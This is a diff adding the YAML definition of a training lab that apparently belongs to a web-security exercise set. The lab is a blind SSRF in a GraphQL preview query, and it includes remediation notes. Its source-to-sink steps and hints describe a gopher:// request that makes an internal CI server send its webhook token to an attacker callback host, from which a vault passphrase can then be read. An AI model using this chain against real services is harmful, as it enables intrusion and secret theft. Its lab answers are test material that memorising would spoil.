@@ -1,0 +1,106 @@
+id: gql-ins-02-ci-hook
+number: 75
+code: GQL-INS-02
+title: The CI server calls you
+category: GraphQL API
+difficulty: Insane
+technique: blind
+techniques:
+- blind
+- url-schemes
+api: graphql
+summary: The beta previewSyncSource query fetches with libcurl and answers only ok; gopher:// makes the CI server
+  send its test hook, with its token, to your callback listener.
+scenario: Bluefin Analytics tests the beta GraphQL API, where sync-source previews and the build server connection
+  are moving. Introspection is off. The internal CI server can send a test webhook to a partner address, and the
+  token it signs hooks with is also accepted when NexaLink connects to it.
+objective: Read the release vault passphrase that connectCi returns.
+application:
+  feature: GraphQL beta → previewSyncSource and connectCi
+  route: POST /graphql/beta
+  entry: /developers
+  operations:
+  - gql.preview_sync_source
+  - gql.ci.connect
+  vulnerable_parameter: url of previewSyncSource
+  accounts:
+  - priya.nair
+api_entry:
+  endpoint: POST /graphql/beta
+  docs: /developers
+engine:
+  worker: imports
+  client: pycurl (libcurl)
+  version: libcurl 8.14.1, pycurl 7.49.1
+  language: Python
+cwe:
+  primary: CWE-918
+  related:
+  - CWE-200
+learning_objectives:
+- Find hidden queries and mutations through field suggestions.
+- Build a complete HTTP POST (headers, Content-Length, JSON body) inside a gopher:// URL for a blind SSRF.
+- Use an internal service's own outbound request to exfiltrate a secret to a callback listener.
+prerequisites:
+- SCH-03
+- GQL-08
+values:
+- name: hook_token
+  kind: token
+  length: 20
+  seed:
+  - corpsim:corpsim.ci.hook_token
+- name: passphrase
+  kind: token
+  length: 20
+  seed:
+  - corpsim:corpsim.ci.release_vault_passphrase
+completion:
+  type: value-disclosure
+  value: passphrase
+  ops:
+  - gql.ci.connect
+  condition: The release vault passphrase appears in what connectCi returned, and in none of your inputs.
+  evidence: The imports service's connectCi job returned the release vault passphrase.
+cloud: {}
+reset:
+  objects: []
+  web_datasets: []
+  cache_keys: []
+  revoke_accounts: []
+  procedure:
+  - The CI server draws a new hook token and a new release vault passphrase.
+web_modes: []
+implementation:
+  vulnerable: services/imports/worker/ops/sync.py#gql-ins-02-ci-hook-vulnerable
+  secure: services/imports/worker/ops/sync.py#gql-ins-02-ci-hook-secure
+source_to_sink:
+- 'POST /graphql/beta, previewSyncSource(url:) { ok } (web: features/imports_graphql.py)'
+- rpc.op('imports', 'gql.preview_sync_source', {url})
+- 'imports: curl_fetch(url) with every protocol; only ok comes back'
+- gopher://ci.nexalink.internal:8080/_POST /api/hooks/test … {"url":"http://<you>.cb.oast.test/"}
+- the CI server's hook arrives with X-CI-Token; connectCi(token:) returns the passphrase
+root_cause: A blind preview still lets libcurl speak gopher://, which can send a whole HTTP POST to an internal
+  service. That service makes its own outbound request carrying a secret, so the attacker never needs to see the
+  preview's answer.
+secure_implementation:
+  summary: previewSyncSource uses safe_fetch, which allows only http and https (R5) and refuses the CI host's
+    internal address (R2 to R4), so the test hook is never triggered.
+  rules:
+  - R5
+  - R2
+  - R3
+  - R4
+remediation:
+- Allow only http and https for previews, and refuse internal destinations after resolution.
+- Internal actions that send outbound requests with credentials need authentication of their own.
+- Do not reuse a webhook signing token as a credential for anything else.
+hints:
+- Field suggestions work on queries too. What would a preview of a sync source be called?
+- The preview only says ok, so you need a side effect you can observe yourself. The CI server can send test hooks.
+- 'A gopher:// URL can carry "POST /api/hooks/test HTTP/1.1", headers, a blank line and a JSON body. Set
+  Content-Length exactly and send Connection: close.'
+- The connection mutation takes the token the CI server signs its hooks with.
+solution: solution.py
+regression_test: tests/e2e/test_labs.py::test_vulnerable_build_is_exploitable[GQL-INS-02]
+walkthrough: walkthrough.md
